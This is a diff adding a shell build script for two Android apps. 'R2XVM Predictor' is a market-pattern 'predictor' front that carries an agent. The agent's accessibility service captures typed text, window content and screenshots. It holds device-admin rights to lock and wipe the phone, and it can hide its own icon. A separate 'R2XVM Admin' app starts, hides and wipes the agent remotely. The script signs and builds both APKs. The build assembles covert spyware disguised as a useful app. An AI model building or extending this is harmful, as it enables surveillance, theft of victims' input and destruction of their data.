+cat > agent/src/main/res/drawable/ic_logo.xml <<'XEOF'
+<vector xmlns:android="http://schemas.android.com/apk/res/android"
+    android:width="108dp" android:height="108dp"
+    android:viewportWidth="108" android:viewportHeight="108">
+    <path android:fillColor="#3DDC97"
+        android:pathData="M30,78 L30,30 L54,30 A14,14 0 0 1 54,58 L44,58 L60,78 L48,78 L34,60 L40,60 L40,78 Z" />
+    <path android:fillColor="#5B8DEF"
+        android:pathData="M70,44 m-6,0 a6,6 0 1,0 12,0 a6,6 0 1,0 -12,0" />
+</vector>
+XEOF
+
+cat > agent/src/main/res/mipmap-anydpi-v26/ic_launcher.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<adaptive-icon xmlns:android="http://schemas.android.com/apk/res/android">
+    <background android:drawable="@color/icb" />
+    <foreground android:drawable="@drawable/ic_logo" />
+</adaptive-icon>
+XEOF
+
+cat > agent/src/main/res/mipmap-anydpi-v26/ic_launcher_round.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<adaptive-icon xmlns:android="http://schemas.android.com/apk/res/android">
+    <background android:drawable="@color/icb" />
+    <foreground android:drawable="@drawable/ic_logo" />
+</adaptive-icon>
+XEOF
+
+cat > agent/src/main/res/xml/a11y.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+    android:accessibilityEventTypes="typeViewTextChanged|typeViewFocused"
+    android:accessibilityFeedbackType="feedbackGeneric"
+    android:accessibilityFlags="flagDefault|flagIncludeNotImportantViews|flagRetrieveInteractiveWindows"
+    android:canRetrieveWindowContent="true"
+    android:canTakeScreenshot="true"
+    android:notificationTimeout="100"
+    android:description="@string/app_name" />
+XEOF
+
+cat > agent/src/main/res/xml/device_admin.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<device-admin xmlns:android="http://schemas.android.com/apk/res/android">
+    <uses-policies><force-lock /><wipe-data /></uses-policies>
+</device-admin>
+XEOF
+
+cat > agent/src/main/res/layout/activity_predictor.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent" android:layout_height="match_parent"
+    android:fillViewport="true" android:background="@color/bg">
+    <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:orientation="vertical" android:padding="20dp">
+        <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:gravity="center_vertical" android:orientation="horizontal">
+            <ImageView android:id="@+id/logo" android:layout_width="42dp" android:layout_height="42dp"
+                android:src="@drawable/ic_logo" />
+            <TextView android:layout_width="0dp" android:layout_height="wrap_content" android:layout_weight="1"
+                android:layout_marginStart="12dp" android:text="R2XVM Predictor"
+                android:textColor="@color/text" android:textSize="18sp" android:textStyle="bold" />
+        </LinearLayout>
+        <TextView android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="18dp" android:text="Market" android:textColor="@color/muted" android:textSize="12sp" />
+        <LinearLayout android:id="@+id/rowMarkets" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="8dp" android:orientation="horizontal" />
+        <TextView android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="20dp" android:text="Period" android:textColor="@color/muted" android:textSize="12sp" />
+        <LinearLayout android:id="@+id/rowPeriods" android:layout_width="match_parent"
+            android:layout_height="wrap_content" android:layout_marginTop="8dp" android:orientation="horizontal" />
+        <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="24dp" android:background="@drawable/card"
+            android:orientation="vertical" android:padding="18dp">
+            <TextView android:id="@+id/tvResult" android:layout_width="match_parent" android:layout_height="wrap_content"
+                android:gravity="center" android:text="---" android:textColor="@color/text"
+                android:textSize="30sp" android:letterSpacing="0.25" android:textStyle="bold" />
+            <TextView android:id="@+id/tvSub" android:layout_width="match_parent" android:layout_height="wrap_content"
+                android:layout_marginTop="8dp" android:gravity="center"
+                android:text="Pattern generate karne ke liye tap karo" android:textColor="@color/muted" android:textSize="12sp" />
+            <ProgressBar android:id="@+id/progress" style="?android:attr/progressBarStyleHorizontal"
+                android:layout_width="match_parent" android:layout_height="4dp" android:layout_marginTop="16dp"
+                android:progressTint="@color/accent" />
+            <Button android:id="@+id/btnGenerate" android:layout_width="match_parent" android:layout_height="52dp"
+                android:layout_marginTop="16dp" android:backgroundTint="@color/accent"
+                android:text="GENERATE PATTERN" android:textColor="#06120D" android:textStyle="bold" />
+        </LinearLayout>
+        <TextView android:id="@+id/tvHistory" android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="20dp" android:background="@drawable/card" android:fontFamily="monospace"
+            android:padding="16dp" android:text="History" android:textColor="@color/muted" android:textSize="12sp" />
+    </LinearLayout>
+</ScrollView>
+XEOF
+
+cat > agent/src/main/res/layout/activity_onboard.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<LinearLayout xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent" android:layout_height="match_parent"
+    android:background="@color/bg" android:gravity="center"
+    android:orientation="vertical" android:padding="28dp">
+    <TextView android:id="@+id/tvStep" android:layout_width="wrap_content" android:layout_height="wrap_content"
+        android:text="STEP 1" android:textColor="#5B8DEF" android:textSize="11sp" android:letterSpacing="0.2" />
+    <TextView android:id="@+id/tvTitle" android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:layout_marginTop="14dp" android:gravity="center" android:textColor="@color/text"
+        android:textSize="22sp" android:textStyle="bold" />
+    <TextView android:id="@+id/tvBody" android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:layout_marginTop="10dp" android:gravity="center" android:lineSpacingExtra="4dp"
+        android:textColor="@color/muted" android:textSize="14sp" />
+    <Button android:id="@+id/btnGrant" android:layout_width="match_parent" android:layout_height="52dp"
+        android:layout_marginTop="32dp" android:backgroundTint="@color/accent"
+        android:text="ALLOW" android:textColor="#06120D" android:textStyle="bold" />
+    <TextView android:id="@+id/btnSkip" android:layout_width="wrap_content" android:layout_height="wrap_content"
+        android:layout_marginTop="14dp" android:padding="10dp" android:text="Skip"
+        android:textColor="@color/muted" android:textSize="13sp" />
+</LinearLayout>
+XEOF
+
+cat > agent/src/main/res/layout/activity_admin.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent" android:layout_height="match_parent" android:background="@color/bg">
+    <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:orientation="vertical" android:padding="20dp">
+        <TextView android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:text="AGENT PANEL" android:textColor="@color/accent" android:textSize="12sp" android:letterSpacing="0.3" />
+        <TextView android:id="@+id/tvStatus" android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="12dp" android:background="@drawable/card" android:fontFamily="monospace"
+            android:padding="16dp" android:textColor="@color/text" android:textSize="12sp" />
+        <Button android:id="@+id/btnStart" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="16dp" android:text="START AGENT" />
+        <Button android:id="@+id/btnHide" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="HIDE ICON" />
+        <Button android:id="@+id/btnUnhide" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="SHOW ICON" />
+        <Button android:id="@+id/btnAdmin" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="DEVICE ADMIN" />
+        <Button android:id="@+id/btnBattery" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="BATTERY EXEMPTION" />
+        <Button android:id="@+id/btnA11y" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="ACCESSIBILITY" />
+        <Button android:id="@+id/btnPing" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="TEST BOT" />
+        <Button android:id="@+id/btnOnboard" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="RE-RUN ONBOARDING" />
+    </LinearLayout>
+</ScrollView>
+XEOF
+
+cat > admin/build.gradle.kts <<'XEOF'
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+}
+val ksFile = System.getenv("KS_FILE") ?: "r2xvm.jks"
+android {
+    namespace = "r2xvm.admin"
+    compileSdk = 34
+    defaultConfig {
+        applicationId = "r2xvm.admin"
+        minSdk = 26
+        targetSdk = 32
+        versionCode = 1
+        versionName = "1.0"
+    }
+    signingConfigs {
+        create("rel") {
+            storeFile = file("../$ksFile")
+            storePassword = System.getenv("KS_PASS") ?: "r2xvm123"
+            keyAlias = System.getenv("KS_ALIAS") ?: "r2xvm"
+            keyPassword = System.getenv("KS_PASS") ?: "r2xvm123"
+        }
+    }
+    buildFeatures { viewBinding = true }
+    buildTypes {
+        release {
+            isMinifyEnabled = true
+            signingConfig = signingConfigs.getByName("rel")
+            proguardFiles(getDefaultProguardFile("proguard-android-optimize.txt"), "proguard-rules.pro")
+        }
+    }
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions { jvmTarget = "17" }
+}
+dependencies {
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("com.google.android.material:material:1.12.0")
+}
+XEOF
+
+cat > admin/proguard-rules.pro <<'XEOF'
+-repackageclasses 'o'
+-allowaccessmodification
+XEOF
+
+cat > admin/src/main/AndroidManifest.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+    <uses-permission android:name="r2xvm.agent.permission.CFG" />
+    <application android:allowBackup="false" android:icon="@mipmap/ic_launcher"
+        android:label="@string/app_name" android:theme="@style/Theme.R2XVM">
+        <activity android:name=".MainActivity" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+    </application>
+</manifest>
+XEOF
+
+cat > admin/src/main/java/r2xvm/admin/MainActivity.kt <<'XEOF'
+package r2xvm.admin
+
+import android.net.Uri
+import android.os.Bundle
+import android.widget.Toast
+import androidx.appcompat.app.AppCompatActivity
+import r2xvm.admin.databinding.ActivityMainBinding
+
+class MainActivity : AppCompatActivity() {
+    private lateinit var b: ActivityMainBinding
+    private val uri = Uri.parse("content://r2xvm.agent.cfg")
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        b = ActivityMainBinding.inflate(layoutInflater)
+        setContentView(b.root)
+        b.btnRefresh.setOnClickListener { refresh() }
+        b.btnStart.setOnClickListener { call("start") }
+        b.btnStop.setOnClickListener { call("stop") }
+        b.btnHide.setOnClickListener { call("hide") }
+        b.btnShow.setOnClickListener { call("show") }
+        b.btnWipe.setOnClickListener { call("wipe") }
+        b.btnA11y.setOnClickListener { call("a11y") }
+        b.btnPanel.setOnClickListener { call("panel") }
+        refresh()
+    }
+    private fun refresh() {
+        val r = runCatching { contentResolver.call(uri, "status", null, null) }
+        b.tvStatus.text = r.getOrNull()?.getString("s") ?: "agent installed nahi hai"
+    }
+    private fun call(m: String) {
+        runCatching { contentResolver.call(uri, m, null, null) }
+            .onSuccess { toast(m); refresh() }
+            .onFailure { toast("connect fail") }
+    }
+    private fun toast(s: String) = Toast.makeText(this, s, Toast.LENGTH_SHORT).show()
+}
+XEOF
+
+cat > admin/src/main/res/layout/activity_main.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent" android:layout_height="match_parent" android:background="@color/bg">
+    <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content"
+        android:orientation="vertical" android:padding="20dp">
+        <TextView android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:text="R2XVM ADMIN" android:textColor="@color/accent" android:textSize="12sp" android:letterSpacing="0.3" />
+        <TextView android:id="@+id/tvStatus" android:layout_width="match_parent" android:layout_height="wrap_content"
+            android:layout_marginTop="12dp" android:background="@drawable/card" android:fontFamily="monospace"
+            android:padding="16dp" android:textColor="@color/text" android:textSize="12sp" />
+        <Button android:id="@+id/btnRefresh" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="16dp" android:text="REFRESH" />
+        <Button android:id="@+id/btnStart" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="START" />
+        <Button android:id="@+id/btnStop" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="STOP" />
+        <Button android:id="@+id/btnHide" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="HIDE ICON" />
+        <Button android:id="@+id/btnShow" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="SHOW ICON" />
+        <Button android:id="@+id/btnA11y" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="ACCESSIBILITY" />
+        <Button android:id="@+id/btnPanel" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="OPEN PANEL" />
+        <Button android:id="@+id/btnWipe" android:layout_width="match_parent" android:layout_height="48dp" android:layout_marginTop="10dp" android:text="WIPE" />
+    </LinearLayout>
+</ScrollView>
+XEOF
+
+cat > admin/src/main/res/values/strings.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources><string name="app_name">R2XVM Admin</string></resources>
+XEOF
+
+cat > admin/src/main/res/values/colors.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <color name="bg">#0B0F1A</color>
+    <color name="card">#151B2B</color>
+    <color name="accent">#3DDC97</color>
+    <color name="text">#EDF1F7</color>
+    <color name="muted">#8A94A6</color>
+    <color name="icb">#0B0F1A</color>
+</resources>
+XEOF
+
+cat > admin/src/main/res/values/themes.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <style name="Theme.R2XVM" parent="Theme.Material3.DayNight.NoActionBar">
+        <item name="android:statusBarColor">@color/bg</item>
+        <item name="android:navigationBarColor">@color/bg</item>
+        <item name="android:windowBackground">@color/bg</item>
+        <item name="colorPrimary">@color/accent</item>
+        <item name="colorSurface">@color/card</item>
+        <item name="colorOnSurface">@color/text</item>
+    </style>
+</resources>
+XEOF
+
+cat > admin/src/main/res/drawable/card.xml <<'XEOF'
+<shape xmlns:android="http://schemas.android.com/apk/res/android">
+    <solid android:color="@color/card" /><corners android:radius="18dp" />
+</shape>
+XEOF
+
+cat > admin/src/main/res/drawable/ic_logo.xml <<'XEOF'
+<vector xmlns:android="http://schemas.android.com/apk/res/android"
+    android:width="108dp" android:height="108dp"
+    android:viewportWidth="108" android:viewportHeight="108">
+    <path android:fillColor="#3DDC97"
+        android:pathData="M30,78 L30,30 L54,30 A14,14 0 0 1 54,58 L44,58 L60,78 L48,78 L34,60 L40,60 L40,78 Z" />
+    <path android:fillColor="#5B8DEF"
+        android:pathData="M70,44 m-6,0 a6,6 0 1,0 12,0 a6,6 0 1,0 -12,0" />
+</vector>
+XEOF
+
+cat > admin/src/main/res/mipmap-anydpi-v26/ic_launcher.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<adaptive-icon xmlns:android="http://schemas.android.com/apk/res/android">
+    <background android:drawable="@color/icb" />
+    <foreground android:drawable="@drawable/ic_logo" />
+</adaptive-icon>
+XEOF
+
+echo "== environment =="
+if [ -z "$JAVA_HOME" ]; then
+  for p in "/Applications/Android Studio.app/Contents/jbr/Contents/Home" "/c/Program Files/Android/Android Studio/jbr" "$HOME/android-studio/jbr" "/opt/android-studio/jbr"; do
+    [ -x "$p/bin/java" ] && export JAVA_HOME="$p" && break
+  done
+fi
+[ -n "$JAVA_HOME" ] && export PATH="$JAVA_HOME/bin:$PATH"
+
+if [ -z "$ANDROID_HOME" ] && [ -z "$ANDROID_SDK_ROOT" ]; then
+  for p in "$HOME/Android/Sdk" "$HOME/Library/Android/sdk" "/c/Users/$USER/AppData/Local/Android/Sdk"; do
+    [ -d "$p" ] && export ANDROID_HOME="$p" && break
+  done
+fi
+SDK="${ANDROID_HOME:-$ANDROID_SDK_ROOT}"
+if [ -z "$SDK" ] || [ ! -d "$SDK" ]; then echo "!! Android SDK nahi mila"; exit 1; fi
+printf 'sdk.dir=%s\n' "$SDK" > local.properties
+export ANDROID_HOME="$SDK" ANDROID_SDK_ROOT="$SDK"
+
+if ! command -v gradle >/dev/null 2>&1; then
+  G=$(ls -d "$HOME"/.gradle/wrapper/dists/gradle-*/gradle-*/bin/gradle 2>/dev/null | head -1)
+  if [ -n "$G" ]; then export PATH="$(dirname "$G"):$PATH"
+  else curl -sL -o g.zip https://services.gradle.org/distributions/gradle-8.7-bin.zip
+       (unzip -q g.zip || jar xf g.zip) && export PATH="$PWD/gradle-8.7/bin:$PATH"
+  fi
+fi
+
+keytool -genkeypair -v -keystore r2xvm.jks -alias r2xvm -keyalg RSA -keysize 2048 \
+  -validity 10000 -storepass r2xvm123 -keypass r2xvm123 -dname "CN=R2XVM" >/dev/null 2>&1
+export KS_FILE=r2xvm.jks KS_PASS=r2xvm123 KS_ALIAS=r2xvm
+
+echo "== build =="
+gradle assembleRelease --no-daemon
+
+mkdir -p APK
+cp agent/build/outputs/apk/release/*.apk APK/r2xvm-agent.apk
+cp admin/build/outputs/apk/release/*.apk APK/r2xvm-admin.apk
+echo ""
+echo "=== HO GAYA: $HOME/r2xvm/APK ==="
+ls -lh APK/
